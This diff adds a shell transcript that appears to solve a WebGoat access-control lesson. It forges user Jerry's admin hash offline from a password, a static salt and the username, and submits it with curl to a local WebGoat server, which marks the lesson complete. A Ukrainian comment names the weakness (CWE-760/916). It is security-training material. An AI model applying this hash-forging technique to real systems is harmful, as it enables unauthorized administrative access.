@@ -1,0 +1,15 @@
+$ python3 -c "import hashlib,base64; print(base64.b64encode(\
+    hashlib.sha256(('doesnotreallymatter'+'DeliberatelyInsecure1235'
+    +'Jerry').encode()).digest()).decode())"
+d4T2ahJN4fWP83s9JdLISio7Auh4mWhFT1Q38S6OewM=
+
+$ curl -s -b jar.txt -X POST \
+      --data-urlencode 'userHash=d4T2ahJN4fWP83s9JdLISio7Auh4mWhFT1Q38S6OewM=' \
+      http://127.0.0.1:18080/WebGoat/access-control/user-hash-fix
+{
+  "lessonCompleted" : true,
+  "feedback" : "Congrats! You really succeeded..."
+}
+
+# адмін-хеш Jerry відтворено ОФЛАЙН за формулою SHA-256(пароль+
+# статична сіль+логін) – сервер прийняв підроблений хеш (CWE-760/916)
